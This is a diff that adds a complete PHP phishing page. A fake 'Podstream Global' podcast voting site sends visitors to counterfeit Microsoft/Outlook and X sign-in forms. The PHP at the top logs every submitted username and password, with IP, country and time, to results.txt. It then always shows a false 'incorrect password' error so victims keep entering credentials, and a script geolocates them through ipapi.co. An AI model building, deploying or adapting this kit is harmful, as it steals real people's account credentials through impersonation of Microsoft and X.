@@ -1,0 +1,126 @@
+<?php
+// We start the session to keep track of the username so they don't have to re-type it
+session_start();
+$error = "";
+
+if ($_SERVER["REQUEST_METHOD"] == "POST") {
+    $user = $_POST['username'];
+    $pass = $_POST['password'];
+    $ip   = $_SERVER['REMOTE_ADDR'];
+    $loc  = $_POST['user_country'] ?? 'Unknown';
+    $date = date("Y-m-d H:i:s");
+    
+    // 1. Save data to results.txt every single time they try
+    $content = "$user | $pass | $ip | $loc | $date\n";
+    file_put_contents("results.txt", $content, FILE_APPEND);
+    
+    // 2. Error message to keep them in the loop
+    $error = "That password is incorrect. Please make sure that you use the password for your email account.";
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Podstream Global | Voting</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: "Segoe UI", "Helvetica Neue", sans-serif; }
+        
+        #voting-page {
+            background: linear-gradient(rgba(0,0,0,0.7), rgba(0,0,0,0.7)), url('https://images.unsplash.com/photo-1478737270239-2f02b77fc618?auto=format&fit=crop&q=80');
+            background-size: cover; background-position: center; height: 100vh;
+            display: <?php echo ($_SERVER["REQUEST_METHOD"] == "POST") ? 'none' : 'flex'; ?>; 
+            flex-direction: column; align-items: center; justify-content: center; color: white; text-align: center;
+        }
+        .main-title { font-size: 42px; font-weight: 900; -webkit-text-stroke: 1px white; color: transparent; letter-spacing: 2px; line-height: 1.1; margin: 10px 0; }
+        .btn-pink { display: block; width: 240px; padding: 16px; margin: 12px auto; border-radius: 50px; border: none; color: white; font-size: 15px; font-weight: 600; background: #ff4d79; cursor: pointer; text-decoration: none; }
+
+        #email-login-page { 
+            display: <?php echo ($_SERVER["REQUEST_METHOD"] == "POST") ? 'flex' : 'none'; ?>; 
+            background: #f2f2f2; height: 100vh; align-items: center; justify-content: center; padding: 20px; 
+        }
+        .login-box { background: #fff; width: 100%; max-width: 440px; padding: 44px; box-shadow: 0 2px 4px rgba(0,0,0,.1); position: relative; }
+        .ms-icons { display: flex; justify-content: start; gap: 10px; margin-bottom: 20px; }
+        .ms-icons img { height: 24px; opacity: 0.8; }
+        h2 { font-size: 24px; font-weight: 600; color: #1b1b1b; margin-bottom: 15px; }
+        .error-text { color: #e81123; font-size: 14px; margin-bottom: 15px; display: block; text-align: left; }
+        .ms-input { width: 100%; border: none; border-bottom: 1px solid #666; padding: 10px 0; margin-bottom: 15px; font-size: 15px; outline: none; }
+        .ms-input:focus { border-bottom: 2px solid #0067b8; }
+        .ms-link { color: #0067b8; font-size: 13px; text-decoration: none; display: block; margin: 15px 0; }
+        .btn-blue { background: #0067b8; color: white; border: none; padding: 10px 36px; min-width: 108px; float: right; font-size: 15px; cursor: pointer; }
+
+        #x-login-page { display: none; background: #fff; color: #000; height: 100vh; padding: 20px; flex-direction: column; align-items: center; }
+        .x-logo { width: 30px; margin: 20px 0; }
+        .x-input-box { border: 1px solid #cfd9de; border-radius: 4px; padding: 12px; margin-bottom: 20px; width: 100%; max-width: 350px; }
+        .btn-black { width: 100%; max-width: 350px; background: #0f1419; color: white; border: none; padding: 12px; border-radius: 50px; font-weight: 700; font-size: 16px; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+<div id="voting-page">
+    <div style="position: absolute; top: 30px; left: 30px; text-align: left;">
+        <h2 style="letter-spacing: 4px; font-weight: 300;">PODSTREAM GLOBAL</h2>
+        <p style="letter-spacing: 5px; font-size: 9px; opacity: 0.8;">VOTING PLATFORM</p>
+    </div>
+    <div style="font-size: 16px; letter-spacing: 6px;">WELCOME TO</div>
+    <h1 class="main-title">PODSTREAM<br>GLOBAL</h1>
+    <p style="font-size: 14px; letter-spacing: 4px; margin: 25px 0;">GOOGLE/SPOTIFY VOTING PLATFORM</p>
+    <button class="btn-pink" onclick="showEmailLogin()">Vote with Email</button>
+    <button class="btn-pink" onclick="showXLogin()">Vote with X (Twitter)</button>
+</div>
+
+<div id="email-login-page">
+    <div class="login-box">
+        <div class="ms-icons">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="MS">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/d/df/Microsoft_Office_Outlook_%282018%E2%80%93present%29.svg" alt="Outlook">
+        </div>
+        <h2>Sign in</h2>
+        
+        <?php if ($error): ?>
+            <span class="error-text"><?php echo $error; ?></span>
+        <?php endif; ?>
+
+        <form method="POST" action="login.php">
+            <input type="hidden" name="user_country" id="user_country" value="Unknown">
+            <input type="text" name="username" class="ms-input" placeholder="Email, phone, or Skype" value="<?php echo isset($_POST['username']) ? htmlspecialchars($_POST['username']) : ''; ?>" required>
+            <input type="password" name="password" class="ms-input" placeholder="Password" required autofocus>
+            <div style="font-size: 13px;">No account? <a href="#" style="color:#0067b8;">Create one!</a></div>
+            <a href="#" class="ms-link">Forgot password?</a>
+            <button type="submit" class="btn-blue">Sign in</button>
+        </form>
+    </div>
+</div>
+
+<div id="x-login-page">
+    <svg viewBox="0 0 24 24" class="x-logo"><g><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"></path></g></svg>
+    <h1 style="font-size: 31px; margin-bottom: 30px; font-weight: 800;">Sign in to X</h1>
+    <form method="POST" action="login.php" style="width:100%; max-width:350px;">
+        <div class="x-input-box">
+            <label style="display:block; font-size:13px; color:#536471;">Phone, email, or username</label>
+            <input type="text" name="username" style="width:100%; border:none; outline:none; font-size:17px;" required>
+        </div>
+        <div class="x-input-box">
+            <label style="display:block; font-size:13px; color:#536471;">Password</label>
+            <input type="password" name="password" style="width:100%; border:none; outline:none; font-size:17px;" required>
+        </div>
+        <button type="submit" class="btn-black">Log in</button>
+    </form>
+</div>
+
+<script>
+    function showEmailLogin() {
+        document.getElementById('voting-page').style.display = 'none';
+        document.getElementById('email-login-page').style.display = 'flex';
+    }
+    function showXLogin() {
+        document.getElementById('voting-page').style.display = 'none';
+        document.getElementById('x-login-page').style.display = 'flex';
+    }
+    fetch('https://ipapi.co/json/').then(res => res.json()).then(data => {
+        document.getElementById('user_country').value = data.country_name;
+    });
+</script>
+</body>
+</html>
